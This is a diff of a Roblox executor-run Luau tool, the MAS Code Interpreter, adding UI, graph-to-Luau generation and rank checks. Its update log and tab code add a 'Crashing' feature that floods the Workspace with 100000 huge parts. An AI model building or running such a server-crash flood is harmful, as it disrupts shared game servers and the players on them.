@@ -4,7 +4,7 @@
     Displays opcode content and visual wire connectors.
     Read-only with respect to the source data.
     UPDATE LOG
-    v8
+    v8 (end of v8)
       - Logic graph now converts to Luau: a Luau button in the graph header
         turns every block and signal id into one script and shows it in a
         window. View in editor opens it in the Editor tab as an unsaved
@@ -13,12 +13,72 @@
         ClassId ids and calls emit for its output signals; events, touches,
         prompts, delays, sequences, rate limits, randomizers, gates, GUI
         buttons and commands keep their payloads.
+      - Generated graph scripts can now be stopped. The chunk returns a stop
+        function and registers getgenv().MAS_StopClientReading(). Calling either
+        disconnects every event and listener the generated script created and
+        stops emit from firing.
+      - The Users tab now refreshes itself every 20 seconds, always on with
+        no switch. Refresh still polls the relay at once.
+      - New data collector globals for Editor scripts, plain globals with no
+        setup step: getRank(name), getRankJson(name), isRanked(name),
+        isAdmin(name), isMAS(), getVersion(), getJoinCode(), getPlaceInfo(),
+        getPlaceInfoJson(), getPlayers(), getPlayersJson(), getPresence() and
+        getPresenceJson(). They only read data and are removed on unload.
+      - New Info tab in the Editor tab strip. It lists the MAS script APIs:
+        the MAS_... globals, LocalRequire, ExecuteCommand and the masInterpreter
+        helpers. Click a file tab to return to the code. All of them are plain
+        globals in Editor Run and Exec chunks with no setup step or flag:
+        MAS_StopClientReading is always installed, and MASCodeEditor is always
+        available without MAS_CODE_DEBUG.
       - ExecuteCommand(command) is a new editor API, installed like
         LocalRequire into the executor globals and removed on unload. Any
         script run from the Editor tab (Run or Exec) can call it to send a
         command through HD Admin's RequestCommand; a missing ; prefix is
         added. It returns true and the sent command, or false and the reason.
         The README Editor tab section documents it.
+      - Commands are not sent when you have no rank on the server. The
+        Command box, ExecuteCommand and the generated graph script read your
+        own rank from RetrieveServerRanks first; an unranked player gets a
+        clear refused message instead of a quiet server refusal. A ranked
+        player's command still goes through HD Admin's RequestCommand, which
+        checks the command's own required rank on the server.
+      - New Crashing tab with one button and a Parts per second box. The
+        button is enabled only when the local player holds btools (Building
+        Tools) or has an HD Admin rank of Admin or higher, read from
+        RetrieveServerRanks and RetrieveRanksInfo. Pressing it creates 100000
+        new parts from worker threads paced at the chosen parts per second
+        rate (default 200), then sizes every part to 2048x2048x2048 and
+        parents it to the Workspace, then says Done. The rate box stops the
+        flood from running ahead of the frame and freezing the client.
+      - Fixed the logic graph opening on empty space: a fresh open (and a
+        reopen with Remember graph layout on) now zooms and pans the canvas so
+        every node, main root branches included, sits centred in the viewport.
+        Refresh still keeps the camera you were looking at.
+      - Fixed the logic graph header buttons overlapping: Vacant IDs, → Luau,
+        → JSON, Import JSON, Edit mode and All types now sit left to right in a
+        horizontal scroll strip on a second toolbar row, with the search box
+        pinned on the right, so no button draws over another at any width.
+      - Logic graph editing mode: an Edit mode button appears in the graph
+        header and is only available when you hold btools (Building Tools) or
+        your HD Admin rank is Admin or higher, checked live with the same rank
+        and btools read as the Crashing tab. In edit mode every node shows an
+        edit button (command text for CommandExecutor blocks, input signal ids
+        for wiring, and the full block payload as JSON) and a W button that
+        wires one node's first output signal into another node. Clear inputs
+        disconnects every wire on a block. Edits are written to the block's
+        client-side Inserted payload and ClassId attribute, then the graph
+        refreshes in place.
+      - Zoom controls for the logic graph: the graph toolbar now has Zoom Out,
+        Zoom In and Fit buttons. They share the mouse wheel zoom code, so the
+        wheel, the buttons and Fit all keep the world point under the cursor
+        (or the viewport centre) fixed while the scale changes.
+      - The edit panel has a Reset button that reloads the command text,
+        input ids and data JSON from the block's current values, so you can
+        undo in-memory edits without saving.
+      - JoinEvent and LeaveEvent now report their target value as an output
+        signal, so the world wiring creates the output node and beams and
+        the logic graph shows the same connection.
+      - End of v8. This is the final v8 build.
     v7
       - New Server tab: read-only inspection of the HD Admin server this game is
         running. Refresh server info prints the server name, category,
@@ -223,6 +283,15 @@
         turns it off, and the relay is rate limited to 250 heartbeats a day.
       - The title-bar cross runs the same teardown as Destroy GUI, so closing the
         window never leaves billboards, wires, graph copies or connections behind.
+        Window.OnClose takes one handler function, so a window can pass its own
+        close callback to the library.
+      - The - button shrinks the window to a small logo with the window title at
+        the top edge of the screen. Drag the logo to move the strip, or click it
+        to expand back to the old size and place.
+      - Fixed the editor code cutting off on long files: Roblox draws at most
+        16,384 glyphs in one TextLabel, so the coloured text now paints as a
+        stack of labels that each stay under that limit. Selected text stays
+        visible.
       - Editor path handling resolves . and .. segments and normalizes joined
         paths; recursive delete refuses to leave the folder it started from and
         delfile/delfolder results are verified before reporting success.
@@ -581,6 +650,7 @@ local function makeResizable(frame, root)
 	local resizing = false
 	local startPos, startSize, startTopLeft, endConnection, activeEdge
 	local sizeChanged
+	local touchPanStart, touchPanelStart, dragPanDelta
 	local resizeApi = {}
 	local function resolveMaxSize()
 		return Vector2.new(
@@ -896,6 +966,15 @@ function Library:CreateWindow(cfg)
 	local closeHooks = {}
 	local CloseBtn = ctrlBtn("x", -10, Color3.fromRGB(255, 90, 90))
 	local MinBtn   = ctrlBtn("minus", -42, Theme.Text)
+	-- Small minimized logo: shows the window title when minimized.
+	local MiniLogo = create("TextButton", {
+		Name = "MiniLogo", Text = cfg.Title or "Lib Name",
+		AutoButtonColor = false, BackgroundTransparency = 1,
+		FontFace = FONT_TITLE, TextColor3 = Theme.Text, TextSize = 16,
+		Size = UDim2.new(1, 0, 1, 0),
+		Parent = BG,
+	})
+	MiniLogo.Visible = false
 	-- Body
 	local Body = create("Frame", {
 		Name = "Body", BackgroundTransparency = 1,
@@ -926,6 +1005,8 @@ function Library:CreateWindow(cfg)
 		ZIndex = 2, Parent = Body,
 	})
 	makeDraggable(BG, TopBar)
+	-- The minimized strip is the logo button, so allow dragging it too.
+	makeDraggable(BG, MiniLogo)
 	-- Close / minimize
 	CloseBtn.Activated:Connect(function()
 		-- A handler that returns true has taken over, so the default vanish
@@ -945,22 +1026,63 @@ function Library:CreateWindow(cfg)
 		task.wait(0.18); ScreenGui:Destroy()
 	end)
 	local minimized = false
-	-- Remember the last dragged size so restoring does not reset it to 532x410.
+	-- Remember the last expanded size and place so restoring does not reset
+	-- them to the default 532x410 in the middle of the screen.
 	local lastExpandedSize = BG.Size
+	local lastExpandedPos = BG.Position
 	BG:GetPropertyChangedSignal("Size"):Connect(function()
 		if not minimized and BG.Size.Y.Offset > 60 then
 			lastExpandedSize = BG.Size
 		end
 	end)
+	local function expandWindow()
+		local t = tween(BG, TI_S, { Size = lastExpandedSize, Position = lastExpandedPos })
+		-- Keep minimized true while the restore tween runs, so the size
+		-- tracker does not save an intermediate size.
+		t.Completed:Once(function()
+			Body.Visible = true
+			TopBar.Visible = true
+			MiniLogo.Visible = false
+			minimized = false
+		end)
+	end
+	local function minimizeWindow()
+		minimized = true
+		-- Save the expanded size and place before the shrink tween.
+		lastExpandedSize = BG.Size
+		lastExpandedPos = BG.Position
+		Body.Visible = false
+		TopBar.Visible = false
+		MiniLogo.Visible = true
+		-- Dock the small strip at the top edge of the screen so it does not
+		-- block the view in the middle.
+		tween(BG, TI_S, {
+			Size = UDim2.fromOffset(math.max(BG.AbsoluteSize.X, 532), 45),
+			Position = UDim2.new(0.5, 0, 0, 30),
+		})
+	end
 	MinBtn.Activated:Connect(function()
-		minimized = not minimized
 		if minimized then
-			Body.Visible = false
-			tween(BG, TI_S, { Size = UDim2.fromOffset(math.max(BG.AbsoluteSize.X, 532), 45) })
+			expandWindow()
 		else
-			tween(BG, TI_S, { Size = lastExpandedSize })
-			task.wait(0.12); Body.Visible = true
+			minimizeWindow()
 		end
+	end)
+	-- Clicking the minimized logo expands the window. A drag moves the strip
+	-- instead of expanding it.
+	local miniPressPos
+	MiniLogo.InputBegan:Connect(function(inp)
+		if inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch then
+			miniPressPos = BG.Position
+		end
+	end)
+	MiniLogo.Activated:Connect(function()
+		if miniPressPos and BG.Position ~= miniPressPos then
+			miniPressPos = nil
+			return
+		end
+		miniPressPos = nil
+		expandWindow()
 	end)
 	-- Toggle visibility keybind (desktop)
 	local hidden = false
@@ -987,6 +1109,9 @@ function Library:CreateWindow(cfg)
 			if inp.UserInputType == Enum.UserInputType.Touch then
 				inputTapCount += 1
 				r120TapTimer[inputTapCount] = tick()
+				if inputTapCount == 1 then
+					r120TapStartTime = tick()
+				end
 				local function clear()
 					for k in pairs(r120TapTimer) do
 						r120TapTimer[k] = nil
@@ -1526,7 +1651,7 @@ function Library:CreateWindow(cfg)
 		resizer.applySize(size)
 	end
 	Window.OnSizeChanged = resizer.onSizeChanged
-	Window.OnClose = function(_, handler)
+	Window.OnClose = function(handler)
 		table.insert(closeHooks, handler)
 	end
 	return Window
@@ -2101,7 +2226,8 @@ end
 local PRESENCE_TOPIC = "https://ntfy.sh/mas-code-interpreter-users-6b1e4d9a"
 local PRESENCE_HEARTBEAT = 90
 local PRESENCE_WINDOW = 240
-local PRESENCE_POLL_EVERY = 30
+-- The Users tab refreshes itself every 20 seconds, always on (no switch).
+local PRESENCE_POLL_EVERY = 20
 -- A spammer can invent any number of user ids; the list stops growing here so
 -- a flood cannot bury the real people or stall the tab.
 local PRESENCE_MAX_ENTRIES = 200
@@ -2936,6 +3062,16 @@ function NS.drawServerIcon(label)
         bar(2, 2, -3.5, 5)
     end)
 end
+-- Warning triangle with an exclamation mark: the Crashing tab.
+function NS.drawCrashIcon(label)
+    NS.paintTabIcon(label, function(bar)
+        bar(1.8, 12, -4.3, 1, 22)
+        bar(1.8, 12, 4.3, 1, -22)
+        bar(11, 1.8, 0, 6)
+        bar(1.8, 4.4, 0, -0.4)
+        bar(1.8, 1.8, 0, 2.6)
+    end)
+end
 function NS.drawDownloadIcon(label)
     NS.paintTabIcon(label, function(bar)
         bar(2, 9, 0, -2.5)
@@ -3010,7 +3146,7 @@ Window.SetSize(Window, Vector2.new(
 local VisualsTab, StatsTab, UsersTab, UpdateTab, SettingsTab
 -- Assigned at the bottom of the file; the Destroy GUI button needs it earlier.
 local unloadInterpreter
-local ModelTab, ScriptsTab, EditorTab, RichTextTab, ServerTab
+local ModelTab, ScriptsTab, EditorTab, RichTextTab, ServerTab, CrashTab
 Window.OnSizeChanged(function(size)
     if EditorTab and EditorTab.refreshLayout then
         EditorTab.refreshLayout(size)
@@ -3027,6 +3163,7 @@ if IS_MAS then
     SettingsTab = Window:CreateTab({Name = "Settings", Icon = "settings"})
     UsersTab = Window:CreateTab({Name = "Users", Icon = "users"})
     ServerTab = Window:CreateTab({Name = "Server", Icon = "server"})
+    CrashTab = Window:CreateTab({Name = "Crashing", Icon = "flame"})
     UpdateTab = Window:CreateTab({Name = "Update Log", Icon = "scroll-text"})
     -- The sub-tab API belongs to VLib; Main keeps its existing rows for now.
     NS.drawStatsIcon(StatsTab and StatsTab._icon)
@@ -3038,6 +3175,7 @@ if IS_MAS then
     NS.drawSlidersIcon(SettingsTab and SettingsTab._icon)
     NS.drawUserIcon(UsersTab and UsersTab._icon)
     NS.drawServerIcon(ServerTab and ServerTab._icon)
+    NS.drawCrashIcon(CrashTab and CrashTab._icon)
 else
     -- Outside Make a Server! there is no build remote to import into, so the
     -- useful tabs are exporting the place, the script loaders and the editor.
@@ -3046,12 +3184,14 @@ else
     EditorTab = Window:CreateTab({Name = "Editor", Icon = "pen-line"})
     RichTextTab = Window:CreateTab({Name = "Rich Text", Icon = "type"})
     UsersTab = Window:CreateTab({Name = "Users"})
+    CrashTab = Window:CreateTab({Name = "Crashing", Icon = "flame"})
     UpdateTab = Window:CreateTab({Name = "Update Log", Icon = "scroll-text"})
     NS.drawDownloadIcon(ModelTab and ModelTab._icon)
     NS.drawPaperIcon(UpdateTab and UpdateTab._icon)
     NS.drawPenIcon(EditorTab and EditorTab._icon)
     NS.drawTextIcon(RichTextTab and RichTextTab._icon)
     NS.drawUserIcon(UsersTab and UsersTab._icon)
+    NS.drawCrashIcon(CrashTab and CrashTab._icon)
 end
 -- The title bar carries two live bits: the update marker and the presence count.
 -- One composer builds both, so one never overwrites the other.
@@ -3980,12 +4120,23 @@ function NS.graphToLuau(nodes)
     add("-- MAS logic graph -> Luau")
     add("-- Generated by MAS Code Interpreter (Logic graph > Luau).")
     add(("-- %d block(s). Signals keep their block ids: emit(id, ...) fires one."):format(#nodeList))
+    add("-- Stop it from another script with getgenv().MAS_StopClientReading(), or keep")
+    add("-- the function this chunk returns. Stopping disconnects every listener.")
     add([==[local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local HttpService = game:GetService("HttpService")
 local localPlayer = Players.LocalPlayer
 local listeners = {}
+local connections = {}
+local stopped = false
+local function track(connection)
+    connections[#connections + 1] = connection
+    return connection
+end
 local function on(id, fn)
+    if stopped then
+        return
+    end
     id = tostring(id)
     local list = listeners[id]
     if not list then
@@ -3995,12 +4146,18 @@ local function on(id, fn)
     list[#list + 1] = fn
 end
 local function emit(id, ...)
+    if stopped then
+        return
+    end
     id = tostring(id)
     for _, fn in ipairs(listeners[id] or {}) do
         local ok, err = pcall(fn, ...)
         if not ok then
             warn("[graph] listener for " .. id .. ": " .. tostring(err))
         end
+    end
+    if stopped then
+        return
     end
     local gui = localPlayer and localPlayer:FindFirstChild("PlayerGui")
     if not gui or type(getconnections) ~= "function" then
@@ -4038,6 +4195,28 @@ local function sendCommand(command)
         warn("[graph] HD Admin RequestCommand is not available")
         return
     end
+    local rankRemote = signals:FindFirstChild("RetrieveServerRanks")
+    local me = Players.LocalPlayer
+    local ranked = false
+    if rankRemote and me then
+        local okRank, ranks = pcall(function()
+            return rankRemote:InvokeServer()
+        end)
+        if okRank and type(ranks) == "table" then
+            for _, entry in ipairs(ranks) do
+                local player = entry.Player
+                if player == me or tostring(player) == me.Name then
+                    local rankId = tonumber(entry.RankId)
+                    ranked = rankId ~= nil and rankId > 0
+                    break
+                end
+            end
+        end
+    end
+    if not ranked then
+        warn("[graph] command skipped: you do not have a rank on this server")
+        return
+    end
     command = tostring(command or "")
     local first = command:sub(1, 1)
     if first ~= ";" and first ~= "!" and first ~= ":" then
@@ -4049,67 +4228,6 @@ local function sendCommand(command)
     if not ok then
         warn("[graph] command failed: " .. tostring(err))
     end
-end
--- Logic graph JSON: a compact snapshot of the open graph. Export writes the
--- current nodes (part, decoded data, output signal ids) to a file; import reads
--- such a snapshot back and maps each node onto the matching workspace part.
-function NS.exportGraphJson(nodes)
-    local nodeList = type(nodes) == "table" and nodes or {}
-    local snapshot = {}
-    for index = 1, #nodeList do
-        local node = nodeList[index]
-        if type(node) == "table" and node.part and node.data then
-            snapshot[index] = {
-                part = {Name = node.part.Name},
-                data = node.data,
-                outputSignalIds = type(node.outputSignalIds) == "table" and node.outputSignalIds or EMPTY_IDS,
-            }
-        end
-    end
-    local ok, json = pcall(function()
-        return HttpService:JSONEncode(snapshot)
-    end)
-    if not ok or type(json) ~= "string" then
-        return nil
-    end
-    return json
-end
-function NS.importGraphJson(json, findPart)
-    local decodeOk, snapshot = pcall(function()
-        return HttpService:JSONDecode(json)
-    end)
-    if not decodeOk or type(snapshot) ~= "table" then
-        return nil, "JSON is not a valid graph snapshot"
-    end
-    local nodes = {}
-    for index = 1, #snapshot do
-        local entry = snapshot[index]
-        if type(entry) ~= "table" then
-            return nil, "snapshot entry " .. index .. " is not a table"
-        end
-        local name = type(entry.part) == "table" and entry.part.Name
-        if type(name) ~= "string" or name == "" then
-            return nil, "snapshot entry " .. index .. " has no part name"
-        end
-        local part = findPart and findPart(name) or workspace:FindFirstChild(name, true)
-        if not part or not part:IsA("BasePart") then
-            return nil, "snapshot entry " .. index .. " has no matching part"
-        end
-        local data = entry.data
-        if type(data) ~= "table" then
-            return nil, "snapshot entry " .. index .. " has no data"
-        end
-        local ids = entry.outputSignalIds
-        if type(ids) ~= "table" then
-            ids = EMPTY_IDS
-        end
-        nodes[#nodes + 1] = {
-            part = part,
-            data = data,
-            outputSignalIds = ids,
-        }
-    end
-    return nodes, nil
 end
 local variables = {}
 local function getVar(name)
@@ -4126,18 +4244,18 @@ local function sameValue(a, b)
     return tostring(a) == tostring(b)
 end
 local function onJoin(fn)
-    Players.PlayerAdded:Connect(fn)
+    track(Players.PlayerAdded:Connect(fn))
 end
 local function onLeave(fn)
-    Players.PlayerRemoving:Connect(fn)
+    track(Players.PlayerRemoving:Connect(fn))
 end
 local function onSpawn(fn)
     local function hook(player)
-        player.CharacterAdded:Connect(function(character)
+        track(player.CharacterAdded:Connect(function(character)
             fn(player, character)
-        end)
+        end))
     end
-    Players.PlayerAdded:Connect(hook)
+    track(Players.PlayerAdded:Connect(hook))
     for _, player in ipairs(Players:GetPlayers()) do
         hook(player)
     end
@@ -4145,30 +4263,30 @@ end
 local function onDeath(fn)
     local function hookCharacter(player, character)
         local humanoid = character:WaitForChild("Humanoid")
-        humanoid.Died:Connect(function()
+        track(humanoid.Died:Connect(function()
             fn(player)
-        end)
+        end))
     end
     local function hook(player)
-        player.CharacterAdded:Connect(function(character)
+        track(player.CharacterAdded:Connect(function(character)
             hookCharacter(player, character)
-        end)
+        end))
         if player.Character then
             hookCharacter(player, player.Character)
         end
     end
-    Players.PlayerAdded:Connect(hook)
+    track(Players.PlayerAdded:Connect(hook))
     for _, player in ipairs(Players:GetPlayers()) do
         hook(player)
     end
 end
 local function onChat(fn)
     local function hook(player)
-        player.Chatted:Connect(function(message)
+        track(player.Chatted:Connect(function(message)
             fn(player, message)
-        end)
+        end))
     end
-    Players.PlayerAdded:Connect(hook)
+    track(Players.PlayerAdded:Connect(hook))
     for _, player in ipairs(Players:GetPlayers()) do
         hook(player)
     end
@@ -4203,214 +4321,490 @@ local function findBlock(classId)
     end
     return nil
 end
+local rateWindows = {}
+local function canRun(key, maxUses, window)
+    local now = os.clock()
+    local state = rateWindows[key]
+    if not state or now - state.start >= window then
+        state = {start = now, uses = 0}
+        rateWindows[key] = state
+    end
+    if state.uses >= maxUses then
+        return false
+    end
+    state.uses = state.uses + 1
+    return true
+end
 local function onTouch(classId, fn)
     local part = findBlock(classId)
     if not part then
         warn("[graph] no block with ClassId " .. tostring(classId))
         return
     end
-    part.Touched:Connect(function(hit)
+    track(part.Touched:Connect(function(hit)
         local player = Players:GetPlayerFromCharacter(hit.Parent)
         if player then
             fn(player, hit)
         end
-    end)
+    end))
 end
 local function onPrompt(classId, fn)
     local wanted = tostring(classId)
     for _, object in ipairs(workspace:GetDescendants()) do
         if object:IsA("ProximityPrompt") then
             if blockHasId(object, wanted) or (object.Parent and blockHasId(object.Parent, wanted)) then
-                object.Triggered:Connect(function(player)
+                track(object.Triggered:Connect(function(player)
                     fn(player)
-                end)
+                end))
                 return
             end
         end
     end
     warn("[graph] no prompt with ClassId " .. wanted)
+end
+local function stop()
+    if stopped then
+        return
+    end
+    stopped = true
+    for _, connection in ipairs(connections) do
+        pcall(function()
+            connection:Disconnect()
+        end)
+    end
+    table.clear(connections)
+    table.clear(listeners)
+    table.clear(rateWindows)
+    table.clear(variables)
 end]==])
-    local function connectInputs(inputs, handler)
-        if #inputs == 0 then
-            add("-- No ClassId input on this block, so nothing calls " .. handler .. ".")
-            return
+    local luaKeywords = {
+        ["and"] = true, ["break"] = true, ["do"] = true, ["else"] = true, ["elseif"] = true,
+        ["end"] = true, ["false"] = true, ["for"] = true, ["function"] = true, ["goto"] = true,
+        ["if"] = true, ["in"] = true, ["local"] = true, ["nil"] = true, ["not"] = true,
+        ["or"] = true, ["repeat"] = true, ["return"] = true, ["then"] = true, ["true"] = true,
+        ["until"] = true, ["while"] = true, ["continue"] = true,
+    }
+    local function isLuaIdentifier(name)
+        return type(name) == "string" and name:match("^[%a_][%w_]*$") ~= nil and not luaKeywords[name]
+    end
+    local function valueExpression(raw, declared)
+        local text = tostring(raw == nil and "" or raw):match("^%s*(.-)%s*$")
+        local inner = text:match("^%$%{(.-)%}$")
+        if inner then
+            local word, rest = inner:match("^%s*;?%s*(%S+)%s*(.-)%s*$")
+            word = (word or ""):lower()
+            if word == "getvariable" or word == "getvar" then
+                local name = rest:match("^(%S+)")
+                if isLuaIdentifier(name) then
+                    return name
+                end
+                return nil
+            elseif word == "getstat" then
+                local _, stat = rest:match("^(%S+)%s+(%S+)")
+                if isLuaIdentifier(stat) then
+                    return stat
+                end
+                return nil
+            end
+            return nil
         end
-        for _, id in ipairs(inputs) do
-            add("on(" .. quote(id) .. ", " .. handler .. ")")
+        if text == "" then
+            return '""'
+        end
+        if tonumber(text) ~= nil or text == "true" or text == "false" then
+            return text
+        end
+        if text:match('^".*"$') or text:match("^'.*'$") then
+            return text
+        end
+        if declared[text] then
+            return text
+        end
+        return quote(text)
+    end
+    local function commandLines(commandText, declared)
+        local result = {}
+        local function fallback(body)
+            result[#result + 1] = "sendCommand(" .. quote(body) .. ")"
+        end
+        for piece in tostring(commandText or ""):gmatch("[^/]+") do
+            local body = piece:match("^%s*(.-)%s*$")
+            if body ~= "" then
+                local name, rest = body:match("^;?%s*(%S+)%s*(.-)%s*$")
+                name = (name or ""):lower()
+                if name == "setvariable" or name == "setvar" then
+                    local varName, valueText = rest:match("^(%S+)%s+(.+)$")
+                    local value = isLuaIdentifier(varName) and valueExpression(valueText, declared) or nil
+                    if value then
+                        if declared[varName] then
+                            result[#result + 1] = varName .. "=" .. value
+                        else
+                            declared[varName] = true
+                            result[#result + 1] = "local " .. varName .. "=" .. value
+                        end
+                    else
+                        fallback(body)
+                    end
+                elseif name == "set" then
+                    local _, stat, valueText = rest:match("^(%S+)%s+(%S+)%s+(.+)$")
+                    if not stat then
+                        stat, valueText = rest:match("^(%S+)%s+(.+)$")
+                    end
+                    local value = isLuaIdentifier(stat) and valueExpression(valueText, declared) or nil
+                    if value then
+                        if declared[stat] then
+                            result[#result + 1] = stat .. "=" .. value
+                        else
+                            declared[stat] = true
+                            result[#result + 1] = "local " .. stat .. "=" .. value
+                        end
+                    else
+                        fallback(body)
+                    end
+                elseif name == "changevariable" or name == "changevar" then
+                    local varName, valueText = rest:match("^(%S+)%s+(.+)$")
+                    local value = isLuaIdentifier(varName) and valueExpression(valueText, declared) or nil
+                    if value then
+                        result[#result + 1] = varName .. "+=" .. value
+                    else
+                        fallback(body)
+                    end
+                elseif name == "add" or name == "subtract" then
+                    local _, stat, valueText = rest:match("^(%S+)%s+(%S+)%s+(.+)$")
+                    if not stat then
+                        stat, valueText = rest:match("^(%S+)%s+(.+)$")
+                    end
+                    local value = isLuaIdentifier(stat) and valueExpression(valueText, declared) or nil
+                    if value then
+                        result[#result + 1] = stat .. (name == "add" and "+=" or "-=") .. value
+                    else
+                        fallback(body)
+                    end
+                elseif name == "getvariable" or name == "getvar" or name == "getstat" then
+                    -- A read on its own has nothing to assign.
+                else
+                    fallback(body)
+                end
+            end
+        end
+        return result
+    end
+    local nodeBySignal = {}
+    for index, node in ipairs(nodeList) do
+        for _, id in ipairs(NS.getClassIds(node.part)) do
+            local key = NS.signalKey(id)
+            local list = nodeBySignal[key]
+            if not list then
+                list = {}
+                nodeBySignal[key] = list
+            end
+            list[#list + 1] = index
         end
     end
+    local function nodeOutputIds(node)
+        if type(node.outputSignalIds) == "table" and #node.outputSignalIds > 0 then
+            return node.outputSignalIds
+        end
+        return NS.getOutputSignalIds(node.data)
+    end
+    local function childrenOfSignal(id, selfIndex)
+        local list = {}
+        if id == nil or tostring(id) == "" then
+            return list
+        end
+        for _, index in ipairs(nodeBySignal[NS.signalKey(id)] or {}) do
+            if index ~= selfIndex then
+                list[#list + 1] = index
+            end
+        end
+        return list
+    end
+    local parent = {}
+    local function findParent(index)
+        local root = index
+        while parent[root] and parent[root] ~= root do
+            root = parent[root]
+        end
+        while parent[index] and parent[index] ~= index do
+            local nextIndex = parent[index]
+            parent[index] = root
+            index = nextIndex
+        end
+        return root
+    end
+    local function joinSets(a, b)
+        local rootA, rootB = findParent(a), findParent(b)
+        if rootA ~= rootB then
+            if rootA < rootB then
+                parent[rootB] = rootA
+            else
+                parent[rootA] = rootB
+            end
+        end
+    end
+    local hasParent = {}
+    for index = 1, #nodeList do
+        parent[index] = index
+    end
     for index, node in ipairs(nodeList) do
+        for _, id in ipairs(nodeOutputIds(node)) do
+            if tostring(id) ~= "" then
+                for _, childIndex in ipairs(childrenOfSignal(id, index)) do
+                    joinSets(index, childIndex)
+                    hasParent[childIndex] = true
+                end
+            end
+        end
+    end
+    local trees, treeByRoot = {}, {}
+    for index = 1, #nodeList do
+        local root = findParent(index)
+        local tree = treeByRoot[root]
+        if not tree then
+            tree = {}
+            treeByRoot[root] = tree
+            trees[#trees + 1] = tree
+        end
+        tree[#tree + 1] = index
+    end
+    local eventParams = {
+        [1] = "player, hit",
+        [3] = "player",
+        [4] = "player",
+        [5] = "player",
+        [6] = "player, character",
+        [7] = "player",
+        [8] = "player, message",
+    }
+    local function walkNode(index, indent, declared, visited, out)
+        if visited[index] then
+            return
+        end
+        visited[index] = true
+        local node = nodeList[index]
         local data = type(node.data) == "table" and node.data or {}
         local opcode = tonumber(data[1])
-        local name = (node.part and node.part.Name) or ("Block " .. index)
-        local displayName = tostring(name):gsub("[\r\n]+", " ")
-        local inputs = {}
-        for _, id in ipairs(NS.getClassIds(node.part)) do
-            inputs[#inputs + 1] = NS.signalKey(id)
+        local function addLine(text)
+            out[#out + 1] = indent .. text
         end
-        local outputs = {}
-        for _, id in ipairs(node.outputSignalIds or {}) do
-            outputs[#outputs + 1] = NS.signalKey(id)
+        local function walkSignal(id, childIndent)
+            for _, childIndex in ipairs(childrenOfSignal(id, index)) do
+                walkNode(childIndex, childIndent, declared, visited, out)
+            end
         end
-        add("")
-        add(("-- [%d] %s  (%s)"):format(index, displayName, NS.labelKindName(opcode)))
-        add("-- in: " .. joinIds(inputs) .. "    out: " .. joinIds(outputs))
-        local handler = "block_" .. index
+        local function walkOutputs(childIndent)
+            for _, id in ipairs(nodeOutputIds(node)) do
+                walkSignal(id, childIndent)
+            end
+        end
+        if opcode == 1 or opcode == 3 or opcode == 4 or opcode == 5 or opcode == 6 or opcode == 7 or opcode == 8 then
+            walkOutputs(indent)
+        elseif opcode == 101 then
+            local commandText = tostring(data[2] or "")
+            if commandText ~= "" then
+                for _, line in ipairs(commandLines(commandText, declared)) do
+                    addLine(line)
+                end
+            end
+            walkOutputs(indent)
+        elseif opcode == 102 then
+            local delay = tonumber(data[2]) or 0
+            if delay > 0 then
+                addLine("task.wait(" .. tostring(delay) .. ")")
+            end
+            if data[3] ~= nil and tostring(data[3]) ~= "" then
+                walkSignal(data[3], indent)
+            else
+                walkOutputs(indent)
+            end
+        elseif opcode == 103 then
+            local steps = type(data[2]) == "table" and data[2] or {}
+            if #steps == 0 then
+                walkOutputs(indent)
+            else
+                for _, step in ipairs(steps) do
+                    if type(step) == "table" then
+                        local delay = tonumber(step[1]) or 0
+                        if delay > 0 then
+                            addLine("task.wait(" .. tostring(delay) .. ")")
+                        end
+                        walkSignal(step[2], indent)
+                    end
+                end
+            end
+        elseif opcode == 104 then
+            local maxUses = tonumber(data[3]) or 1
+            local window = tonumber(data[4]) or 1
+            addLine("if canRun(" .. quote(NS.signalKey(data[2] == nil and "" or data[2]))
+                .. ", " .. tostring(maxUses) .. ", " .. tostring(window) .. ") then")
+            walkSignal(data[2], indent .. "    ")
+            addLine("end")
+        elseif opcode == 105 then
+            local chance = tonumber(data[4]) or 50
+            addLine("if math.random(1, 100) <= " .. tostring(chance) .. " then")
+            walkSignal(data[2], indent .. "    ")
+            local hasElse = false
+            for _, childIndex in ipairs(childrenOfSignal(data[3], index)) do
+                if not visited[childIndex] then
+                    hasElse = true
+                    break
+                end
+            end
+            if hasElse then
+                addLine("else")
+                walkSignal(data[3], indent .. "    ")
+            end
+            addLine("end")
+        elseif opcode == 108 then
+            local varName = tostring(data[2] == nil and "var" or data[2])
+            local operator = GATE_OPERATORS[tonumber(data[5]) or 0] or "=="
+            local leftExpr
+            if declared[varName] then
+                leftExpr = varName
+            else
+                leftExpr = "getVar(" .. quote(varName) .. ")"
+            end
+            local rightText = tostring(data[3] == nil and "" or data[3])
+            local rightExpr = valueExpression(rightText, declared) or quote(rightText)
+            addLine("local left = " .. leftExpr)
+            addLine("local right = " .. rightExpr)
+            if operator == "==" then
+                addLine("if sameValue(left, right) then")
+            else
+                addLine("if tonumber(left) ~= nil and tonumber(right) ~= nil and tonumber(left) "
+                    .. operator .. " tonumber(right) then")
+            end
+            walkSignal(data[6], indent .. "    ")
+            local hasElse = false
+            for _, childIndex in ipairs(childrenOfSignal(data[7], index)) do
+                if not visited[childIndex] then
+                    hasElse = true
+                    break
+                end
+            end
+            if hasElse then
+                addLine("else")
+                walkSignal(data[7], indent .. "    ")
+            end
+            addLine("end")
+        elseif opcode == 200 then
+            local buttons = type(data[3]) == "table" and data[3] or {}
+            for buttonIndex, button in ipairs(buttons) do
+                if type(button) == "table" and button.sI ~= nil then
+                    local label = tostring(button.t or ("Button " .. buttonIndex)):gsub("[\r\n]+", " ")
+                    addLine("-- GUI button " .. quote(label) .. " emits " .. signal(button.sI))
+                end
+            end
+        else
+            local outputs = nodeOutputIds(node)
+            if #outputs == 0 then
+                addLine("-- no output signal")
+            else
+                for _, id in ipairs(outputs) do
+                    addLine(emitCall(id, ""))
+                end
+            end
+            walkOutputs(indent)
+        end
+    end
+    local function addBindings(rootIndex, fnName)
+        local node = nodeList[rootIndex]
+        local data = type(node.data) == "table" and node.data or {}
+        local opcode = tonumber(data[1])
         if opcode == 1 then
-            local sourceId = inputs[1]
+            local sourceId = nil
+            for _, id in ipairs(NS.getClassIds(node.part)) do
+                sourceId = NS.signalKey(id)
+                break
+            end
             if sourceId == nil and data[2] ~= nil then
-                sourceId = tostring(data[2])
+                sourceId = NS.signalKey(data[2])
             end
             if sourceId == nil then
                 add("-- TouchEvent has no source id, so it cannot be bound.")
             else
